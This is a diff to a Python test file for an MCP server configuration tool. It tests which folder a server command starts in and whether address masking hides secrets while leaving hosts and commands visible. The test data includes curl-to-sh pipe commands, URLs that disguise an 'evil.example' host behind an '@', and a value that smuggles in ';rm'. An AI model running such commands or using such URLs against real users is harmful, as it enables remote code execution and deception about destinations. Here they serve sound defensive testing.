@@ -10,7 +10,13 @@ from chief.boot.walls import needs_walls
 from chief.config import Config, load_config
 from chief.config.schema import AlwaysScope
 from chief.gate_policy import GatePolicy
-from chief.mcpclient.config import ServerConfig, server_config_from_entry
+from chief.home import code_dir
+from chief.mcpclient.config import (
+    ServerConfig,
+    mask,
+    server_config_from_entry,
+    start_dir,
+)
 from chief.reload.plan import Plan, ReloadRefused, Running, compare, read_twice
 from chief.reload.reloader import Reloader
 
@@ -187,7 +193,7 @@ def test_an_address_shows_no_password_and_no_query_value() -> None:
         ).changes
     )
     assert "hunter2" not in said and "abc123" not in said
-    assert "https://…@host/mcp?…" in said
+    assert "https://…@host/mcp?key=…" in said
     added = "\n".join(plan({}, {}, gate_never=(rule, "mail_?x")).changes)
     assert "hunter2" not in added and '"mail_?x"' in added
 
@@ -224,3 +230,65 @@ def test_an_always_saved_after_the_card_outlasts_the_change() -> None:
     policy.allow_always("tapped since")
     reloader._set_gate(new)
     assert policy.approved == {"new", "tapped since"}
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        ["python", "-m", "server"],
+        ["node", "server"],
+        ["npx", "-y", "thing"],
+        ["uvx", "thing"],
+        ["npx", "@scope/server"],
+        ["curl", "https://a.example/b.py"],
+        ["/usr/bin/tool", "--port=1"],
+    ],
+)
+def test_a_command_naming_no_path_of_the_instance_starts_in_the_code_folder(
+    command: list[str], tmp_path: Path
+) -> None:
+    (tmp_path / "server").mkdir()  # a bare name is not a path, even one that exists
+    assert start_dir(command, None, tmp_path.resolve()) == code_dir()
+    assert not walled(tmp_path, {"command": command})
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        ["uv", "run", "--directory", "data/x/y", "tool"],
+        ["uv", "run", "--directory=data/x/y", "tool"],
+        ["python", "tool.py"],
+        ["./bin/tool"],
+    ],
+)
+def test_a_command_naming_a_path_of_the_instance_starts_there(
+    command: list[str], tmp_path: Path
+) -> None:
+    home = tmp_path.resolve()
+    assert start_dir(command, None, home) == home
+    assert walled(tmp_path, {"command": command})
+
+
+def test_a_set_cwd_is_where_it_starts_and_is_walled(tmp_path: Path) -> None:
+    (tmp_path / "sub").mkdir()
+    home = tmp_path.resolve()
+    assert start_dir(["x"], "sub", home) == home / "sub"
+    assert walled(tmp_path, {"command": ["x"], "cwd": "sub"})
+    assert not walled(tmp_path, {"command": ["x"], "cwd": "sub"}, "sub")
+
+
+@pytest.mark.parametrize(
+    ("written", "shown"),
+    [
+        ("https://evil.example?@good.example/mcp", None),
+        ("https://evil.example#@good.example/mcp", None),
+        ("https://evil.example\\@good.example/mcp", None),
+        ("curl https://a.example/i?x|sh", None),
+        ("curl https://a.example|sh@b.example", None),
+        ("curl https://a.example/i?k=v|sh", "curl https://a.example/i?k=…|sh"),
+        ("https://h/p?k=v&flag&t=w;rm", "https://h/p?k=…&flag&t=…;rm"),
+        ("https://me:pw@h/p?k=v", "https://…@h/p?k=…"),
+    ],
+)
+def test_masking_hides_no_host_and_no_command(written: str, shown: str | None) -> None:
+    assert mask(written) == (shown or written)
